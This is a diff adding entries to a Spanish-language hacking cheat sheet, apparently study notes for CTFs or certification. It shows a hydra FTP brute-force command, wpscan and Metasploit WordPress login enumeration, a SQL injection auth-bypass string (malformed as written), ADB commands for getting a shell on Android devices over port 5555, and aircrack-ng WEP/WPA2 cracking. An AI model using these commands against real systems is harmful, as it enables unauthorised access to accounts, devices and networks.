@@ -14,6 +14,19 @@ _**## SCANNING NETWORK:**_
 
 `hydra -l chris -P /usr/share/seclists/Passwords/probable-v2-top1575.txt ftp://10.10.65.160 -V`
 
+
+# Web hacking:
+
+## WordPress
+
+- wpscan -url http://[ip]:[port]/[wp folder] -u usuario - P passlist.txt
+
+- Metasploit auxiliary/scanner/http/wordpress_login_enum
+
+##SQLi
+
+- Auth bypass: admin'OR==1 –
+
 # Codificación y Cryptografía
 
 * De/Codificación: https://www.boxentriq.com/ (base64, Hex,...)
@@ -25,6 +38,9 @@ _**## SCANNING NETWORK:**_
 Si tenemos estos dos ficheros el .asc contiene la clave privada
 
 ** Criptool (Windows)
+
+** SNOW (Windows):
+- SNOW.exe -C -p "password" textfile.txt
 
 
 
@@ -39,6 +55,19 @@ Si tenemos estos dos ficheros el .asc contiene la clave privada
 ** https://jsconsole.com/ (Ejecución de código)
 
 ** https://beautifytools.com/javascript-obfuscator.php# (Ofuscador JavaScript)
+
+
+# Mobile Hacking:
+
+1- nmap ip -sV -p 5555    (Scan for adb port)
+2- adb connect IP:5555    (Connect adb with parrot)
+3- adb shell              (Access mobile device on parrot)
+
+
+# WIFI Hacking:
+
+- WEB: aircrack-ng [pcap file]
+- WPA2: aircrack-ng -a2 -b [BSSID] -w [passwordlist] [wpa2pcapfile]
 
 
 # SMB
